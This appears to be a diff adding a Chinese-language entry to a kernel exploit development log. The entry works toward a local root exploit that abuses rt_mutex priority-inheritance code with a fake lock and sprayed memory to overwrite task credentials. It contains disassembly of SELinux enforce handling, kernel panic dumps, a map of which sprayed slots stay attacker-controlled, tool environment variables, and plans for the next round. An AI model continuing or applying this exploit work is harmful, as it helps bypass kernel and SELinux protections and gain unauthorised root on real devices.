@@ -8301,3 +8301,45 @@ marks：ps-cred=ffffffc1ceb22dc0（g_task） mycred=0
        ⇒ 设 G12_PS_PRIO=139（task->prio=139）并去掉 G12_PS_NO_PRIO，期望"进 erase 但不 requeue"；
    (b) 或让 insert 有活父节点：预先把假锁 lk 的 waiters 树根写成 lk 自身（自环），使 rb_insert 有父节点。
    判据：marks 出现 fx4 getuid=0，或 /proc/<pid>/status 的 Uid: 0 0 0 0。
+
+## A572（round 1217/1218）★★ 喷涂区实测映射：只有部分槽归我们，0x18/0x20/0x38 被内核数据覆盖
+```
+工具新增（p78=dff6c241 / p79=69e578aa / p80=e1ac7c3f）：
+  G12_PS_MAPCAL=1      —— 一次写 16 个哨兵 0x5a5a0000+i（做映射标定）
+  G12_PS_WADDR_SLOT=a,b —— WADDR 写到任意代码槽（可多槽），值取 WADDR_ABS 或 g_my_cred+4
+
+【1】sel_read_enforce 反汇编（getenforce 的真实读取点）
+  ffffff8008514574 <sel_read_enforce>:
+     +0x1c adrp x9, 0xffffff800a4e5000 <rkp_init_data>
+     +0x44 ldr  w8, [x9, #512]        ⇒ 与 sel_write_enforce 同一个 0xffffff800a4e5200
+  ⇒ getenforce 也读这个只读变量 ⇒ Permissive 路线**彻底封死**（KP1959 已证读写行为不同）
+
+【2】KP1964（p80：lk=bits+0x60、WADDR 槽 0x18,0x20、值=cred+4）实测
+  pc = rt_mutex_adjust_prio_chain+0x304，fault = 00000078b4000be0
+  +0x304 是 `ldr x8,[x8,#56]`，x8 = *(lk+0x18)；本次 lk+0x18 = bits+0x78
+  ⇒ 读到的是**用户态残留指针**（0x78b4000ba8 这类），不是我们写的 0
+
+【3】★ 从同一份 KP 的栈转储直接读出真实槽位（waiter=0x3ce0，bits=0x3cd8）
+  bits+0x00..0x07 = 0                     ✓ 我们的值
+  bits+0x08       = 0                     ✓（parent_color，MC_TARGET=8 ⇒ target-8=0）
+  bits+0x10       = 0                     ✓（rb_right）
+  bits+0x18       = 0000000e              ✗ 被覆盖（不是我们的 LEFT_ABS=0）
+  bits+0x20       = 00000078              ✗ 被覆盖（不是我们的 WADDR）
+  bits+0x28       = 0000000000400200      ✗
+  bits+0x38       = ffffffc1ffb4f640      ✗（不是我们写的 g_task）
+  bits+0x40       = ffffff803559bd38      ✓ = lk（我们写的，唯一稳定存活的关键槽）
+  bits+0x48/0x50  = ffffffc0d78a9808 / …8f40   ✗ 内核指针
+  bits+0x58..     = 内核指针/垃圾
+  ⇒ **结论：0x08/0x10/0x40 受控；0x18/0x20/0x38/0x48/0x50 会被内核数据覆盖**
+  ⇒ 之前"rw_left=bits+0x18"的几何假设不成立（那一格不是我们的）
+  ⇒ 也能解释为什么 KP1952 的写目标来自 fw+0x20：那次 0x18/0x20 恰好没被覆盖（运行间差异）
+
+【4】lk 选择的新约束（由 [3] 推出）
+  lk 既要是"解锁状态的自旋锁"（[lk]=0、[lk+8]=0），又要让 *(lk+0x18)=0（leftmost 为 NULL 才不 BUG），
+  还要让 *(lk+0x10)=0（requeue 插入走 parent=NULL 安全路径）。
+  在已知受控槽里同时满足这三条的位置：暂无（0x40 稳定但 lk+0x10/0x18 落在被覆盖区）。
+★ 下一轮（A573）方向：
+   (a) 找出第二批稳定受控槽：把 WADDR_SLOT 依次设成 0x28/0x30/0x00/0x08 各跑一次，
+       每次都从 KP 转储核对"我们写的值是否出现在 bits+X"，建立**受控槽白名单**；
+   (b) 用受控槽重排假锁：把 lk 放在 0x08（[lk]=0、[lk+8]=0=0x10、[lk+0x10]=0x18? 若 0x18 不可控则失败）
+       —— 若 0x18 永远不可控，就必须换载体（把假锁放到别的栈缓冲/别的 syscall 参数里）。
